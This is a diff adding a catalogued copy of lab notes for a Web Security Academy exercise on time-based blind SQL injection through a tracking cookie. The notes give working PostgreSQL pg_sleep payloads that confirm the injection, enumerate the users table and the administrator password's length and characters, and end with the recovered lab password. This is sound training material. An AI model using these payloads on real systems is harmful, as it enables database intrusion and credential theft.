@@ -1,0 +1,48 @@
+id: wsa/sql-injection/lab-14/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-14/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-14/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: d46e8a13c9d0eafa0bda7be74d14d2981530705b14fb492583d7bdf463879485
+ingest_hash: d85f0c741547c6333804402b167baf20442b13495093847adc4612e876d9a42f
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #14 - Blind SQLi with time delays and informational retrieval
+
+  Vulnerable parameter - tracking cookie
+
+  End Goals:
+  - Exploit time-based blind SQLi to output the administrator password
+  - Login as the administrator user
+
+  Analysis:
+
+  1) Confirm that the parameter is vulnerable to SQLi
+
+  ' || pg_sleep(10)--
+
+  2) Confirm that the users table exists in the database
+
+  ' || (select case when (1=0) then pg_sleep(10) else pg_sleep(-1) end)--
+
+  ' || (select case when (username='administrator') then pg_sleep(10) else pg_sleep(-1) end from users)--
+
+  3) Enumerate the password length
+
+  ' || (select case when (username='administrator' and LENGTH(password)>20) then pg_sleep(10) else pg_sleep(-1) end from users)--
+  -> length of password is 20 characters
+
+  4) Enumerate the administrator password
+
+  ' || (select case when (username='administrator' and substring(password,1,1)='a') then pg_sleep(10) else pg_sleep(-1) end from users)--
+
+  13ipnob7l2dkjp3drryy
